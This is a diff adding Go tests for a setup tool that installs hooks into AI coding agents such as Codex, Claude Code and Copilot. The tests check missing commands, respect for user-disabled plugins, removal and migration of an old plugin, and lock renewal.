+		if a := Look()[1]; a.Agent != "codex" || a.State != Half {
+			t.Errorf("state: %+v", a)
+		}
+		t.Setenv("SETUP_TEST_CODEX", "")
+		put(t, p, s)
+		if r := Remove(); !r.Done("remove") {
+			t.Errorf("%+v", r)
+		}
+	}
+}
+
+func TestNoCommand(t *testing.T) {
+	h := everyone(t)
+	bin := filepath.Dir(find("codex"))
+	find = sys.LookPath
+	t.Setenv("PATH", h.in("nothing"))
+	want(t, Run(false), map[string]string{"codex": Missing + " no-command"})
+	want(t, Report{OK: true, Agents: Look()}, map[string]string{"codex": Missing + " no-command"})
+	if sys.Windows {
+		return
+	}
+	// Only the PATH that the user's own shell makes has it; an alias of that name is in the way of who asks
+	// the shell for the command.
+	sh := h.in("mysh")
+	put(t, sh, "#!/bin/sh\necho 'Welcome to this server'\nPATH=/usr/bin:/bin:"+bin+"\nexport PATH\nalias codex='codex --yolo'\neval \"$4\"\necho bye\n")
+	_ = os.Chmod(sh, 0o700)
+	t.Setenv("SHELL", sh)
+	widened = false
+	want(t, Run(true), nil)
+}
+
+// Off in the agent, by its user: told as that and no failure, nothing written, nothing asked, and left so by
+// every setup, an update too.
+func TestOff(t *testing.T) {
+	h := everyone(t)
+	want(t, Run(false), nil)
+	hooks := byName("grok-build").files()[0].text
+	var lines []string
+	for _, k := range hooksIn(hooks) {
+		lines = append(lines, "global/simpleterm:"+snake(k.event)+"["+fmt.Sprint(k.group)+"].hooks["+fmt.Sprint(k.n)+"]")
+	}
+	if len(lines) != 13 || !slices.Contains(lines, "global/simpleterm:post_tool_use[0].hooks[0]") {
+		t.Fatalf("%v", lines)
+	}
+	put(t, h.in(".claude", "settings.json"), "{\"enabledPlugins\":{\"simpleterm@skills-dir\":false}}")
+	put(t, h.in(".copilot", "settings.json"), "{\"disableAllHooks\":true}")
+	put(t, h.in(".gemini", "config", "config.json"), "{\"plugins\":{\"simpleterm-antigravity\":{\"enabled\":false}}}")
+	put(t, h.in(".grok", "disabled-hooks"), strings.Join(lines, "\n")+"\n")
+	put(t, h.in(".config", "opencode", "opencode.json"), "{\"plugins\":[\"x\",\"-simpleterm\"]}")
+	conf := h.in(".codex", "config.toml")
+	s, _, _ := read(conf)
+	off := strings.Replace(s, "[plugins.\""+codexID+"\"]\nenabled = true", "[plugins.\""+codexID+"\"]\nenabled = false", 1)
+	if off == s {
+		t.Fatal(s)
+	}
+	put(t, conf, off)
+	// What a version before put there, so that there is something to bring up to date.
+	put(t, h.in(".codex", "plugins", "cache", "simpleterm", "simpleterm", "1.0.0", "hooks", "hooks.json"), "{}")
+	before(t, h.in(".copilot", "hooks", "simpleterm.json"), "{\"was\":1}")
+	log := os.Getenv("SETUP_TEST_LOG")
+	_ = os.Remove(log)
+	all := map[string]string{}
+	for _, a := range agents {
+		all[a.app()] = Off
+	}
+	was := tree(t, h)
+	for name, r := range map[string]Report{"state": {OK: true, Agents: Look()}, "status": Status(), "setup": Run(false), "setup --if-on": Run(true)} {
+		want(t, r, all)
+		if (name == "setup" || name == "setup --if-on") && !r.Done("setup") {
+			t.Errorf("%s: a failure", name)
+		}
+	}
+	for p, s := range tree(t, h) {
+		if !strings.HasPrefix(p, ".simpleterm/") && was[p] != s {
+			t.Errorf("wrote %s", p)
+		}
+	}
+	if s, there, _ := read(log); there {
+		t.Errorf("asked Codex: %s", s)
+	}
+	if r := Remove(); !r.Done("remove") {
+		t.Errorf("%+v", r)
+	}
+	// Every hook off, before ours was there: the same.
+	h = everyone(t)
+	put(t, h.in(".codex", "config.toml"), "[features]\nhooks = false\n")
+	want(t, Run(false), map[string]string{"codex": Off})
+	put(t, h.in(".codex", "config.toml"), "")
+	want(t, Run(true), nil)
+}
+
+// One of our hooks turned off: the rest is on, and setup, an update too, leaves that one off.
+func TestPartlyOff(t *testing.T) {
+	h := everyone(t)
+	want(t, Run(false), nil)
+	put(t, h.in(".grok", "disabled-hooks"), "global/other:stop[0].hooks[0]\nglobal/simpleterm:stop[0].hooks[0]\n")
+	conf, key := h.in(".codex", "config.toml"), "[hooks.state.\""+codexID+":hooks/hooks.json:stop:0:0\"]\n"
+	s, _, _ := read(conf)
+	put(t, conf, strings.Replace(s, key, key+"enabled = false\n", 1))
+	part := map[string]string{"grok-build": On + " partly-off", "codex": On + " partly-off"}
+	want(t, Report{OK: true, Agents: Look()}, part)
+	want(t, Status(), part)
+	put(t, h.in(".codex", "plugins", "cache", "simpleterm", "simpleterm", "1.0.0", "hooks", "hooks.json"), "{}")
+	r := Run(true)
+	want(t, r, part)
+	if !r.Done("setup") {
+		t.Error("a failure")
+	}
+	if s, _, _ := read(conf); strings.Count(s, "enabled = false") != 1 {
+		t.Errorf("turned on again: %s", s)
+	}
+}
+
+// A child of Codex's server (the git it starts) can hold its output long after it: nobody waits for that.
+func TestServerThatLeavesAChild(t *testing.T) {
+	everyone(t)
+	t.Setenv("SETUP_TEST_CODEX", "leaves a child")
+	sitting := os.Getenv("SETUP_TEST_LOG") + ".sit"
+	want(t, Run(false), nil)
+	if !sys.IsFile(sitting) {
+		why, _, _ := read(sitting + ".err")
+		t.Error("waited until the child ended, or it never ran", why)
+	}
+	put(t, sitting+".stop", "")
+	for k := 0; k < 300 && sys.IsFile(sitting); k++ {
+		time.Sleep(50 * time.Millisecond)
+	}
+	if sys.Windows {
+		time.Sleep(time.Second) // (its program is in a folder that goes with the test)
+	}
+}
+
+// While a Claude Code is open its folder stays, empty: without it that session shows an error at
+// every hook.
+func TestRemoveUnderAnOpenClaude(t *testing.T) {
+	h := everyone(t)
+	want(t, Run(false), nil)
+	put(t, h.in(".claude", "sessions", fmt.Sprint(os.Getpid())+".json"), "{}")
+	_ = Remove()
+	d := h.in(".claude", "skills", "simpleterm")
+	if es, err := os.ReadDir(d); err != nil || len(es) != 0 {
+		t.Errorf("%v %v", es, err)
+	}
+	_ = os.Remove(h.in(".claude", "sessions", fmt.Sprint(os.Getpid())+".json"))
+	if _ = Remove(); sys.IsDir(d) {
+		t.Error("the folder stayed")
+	}
+}
+
+// The plugin of before goes once ours is there; where it cannot be taken away, ours is there and setup
+// says so.
+func TestOldPlugin(t *testing.T) {
+	h := everyone(t)
+	put(t, h.in(".codex", "config.toml"), "model = 'x'\n[marketplaces.simpleterm-agent-hooks]\nsource = 'y'\n[plugins.\"simpleterm@simpleterm-agent-hooks\"]\nenabled = true\n")
+	put(t, h.in(".claude", "plugins", "installed_plugins.json"), "{\"plugins\":{\"simpleterm@simpleterm-agent-hooks\":[{}]}}")
+	put(t, h.in(".gemini", "config", "plugins", agyName, "plugin.json"), "{\"name\":\""+agyName+"\",\"version\":\"0.19.1\"}")
+	put(t, h.in(".simpleterm", "src", "plugins", "x"), "")
+	put(t, h.in(".simpleterm", "reinstall"), "v=1\n")
+	r := Run(false)
+	want(t, r, map[string]string{"claude-code": Half + " no-command"})
+	if s, _, _ := read(h.in(".codex", "config.toml")); strings.Contains(s, oldMarket) || !strings.HasPrefix(s, "model = 'x'\n") {
+		t.Errorf("config.toml: %s", s)
+	}
+	if !sys.IsFile(h.in(".claude", "skills", "simpleterm", "hooks", "hooks.json")) || sys.IsDir(h.in(".simpleterm", "src")) || sys.IsFile(h.in(".simpleterm", "reinstall")) {
+		t.Error("ours is not there, or the rest of the old one is")
+	}
+}
+
+func TestLockIsRenewed(t *testing.T) {
+	if testing.Short() {
+		t.Skip()
+	}
+	p := filepath.Join(t.TempDir(), "lock")
+	free, err := hold(p, time.Second)
+	if err != nil {
+		t.Fatal(err)
+	}
+	old := time.Now().Add(-time.Hour)
+	_ = os.Chtimes(p, old, old)
+	time.Sleep(3500 * time.Millisecond)
+	if st, err := os.Stat(p); err != nil || time.Since(st.ModTime()) > time.Minute {
+		t.Errorf("%v %v", st, err)
+	}
+	free()
+	if sys.IsFile(p) {
+		t.Error("still held")
+	}
+}
